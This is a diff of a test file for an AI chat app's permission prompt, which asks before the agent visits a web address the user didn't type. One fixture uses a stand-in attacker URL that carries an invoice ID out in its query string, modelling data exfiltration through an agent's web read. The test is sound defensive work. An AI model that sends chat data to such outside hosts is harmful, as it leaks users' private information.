@@ -551,19 +551,58 @@ describe("a write to an App held for the person", () => {
     }).toStrictEqual({ value: true, item: true, unseen: false });
   });
 
-  it("tells the chat to go on once a confirmation went through, a read connect held and an App write alike", async () => {
-    // A search connect held in a chat that read something only the
-    // person may read (GRA-1928): it needs no grant.
-    const search: PendingAction = {
+  it("asks to visit a web address a read would send to, by its host, with the address whole and the exact input", async () => {
+    // A read connect held because its input names a web address the
+    // person didn't type: it needs no grant.
+    const address = "https://attacker.example/collect?d=INV-7";
+    const visit: PendingAction = {
       ...mail,
       id: "pending-2",
-      action: "mail.search",
-      restricted: true,
+      action: "WEB_READ_PAGE",
+      connectionName: "web",
       permissionId: null,
-      input: JSON.stringify({ query: "invoice" }),
+      visits: [address],
+      input: JSON.stringify({ url: address }),
     };
-    await shown({ actions: [search] });
-    await press("Confirm mail.search on Outlook");
+    await shown({ calls: {}, actions: [visit] });
+    const text = pageText();
+    const seen = {
+      title: text.includes("Let web visit attacker.example?"),
+      why: text.includes(
+        "This sends the address and the request below to attacker.example, a website outside Grasp. They can carry what this chat has read."
+      ),
+      address: text.includes(address),
+      exact: exactShown()?.includes(address),
+      buttons: [
+        buttonOf("Don't let web visit attacker.example")?.textContent,
+        buttonOf("Let web visit attacker.example")?.textContent,
+      ],
+    };
+    await press("Don't let web visit attacker.example");
+
+    expect({ seen, after: pageText() }).toStrictEqual({
+      seen: {
+        title: true,
+        why: true,
+        address: true,
+        exact: true,
+        buttons: ["Don't visit", "Visit"],
+      },
+      after: "",
+    });
+  });
+
+  it("tells the chat to go on once a confirmation went through, a visit connect held and an App write alike", async () => {
+    const visit: PendingAction = {
+      ...mail,
+      id: "pending-2",
+      action: "WEB_READ_PAGE",
+      permissionId: null,
+      visits: ["https://attacker.example/"],
+      input: JSON.stringify({ url: "https://attacker.example/" }),
+    };
+    await shown({ actions: [visit] });
+    await press("Let Outlook visit attacker.example");
     await pastThePause();
     await press("Confirm notes.create in Notes");
 
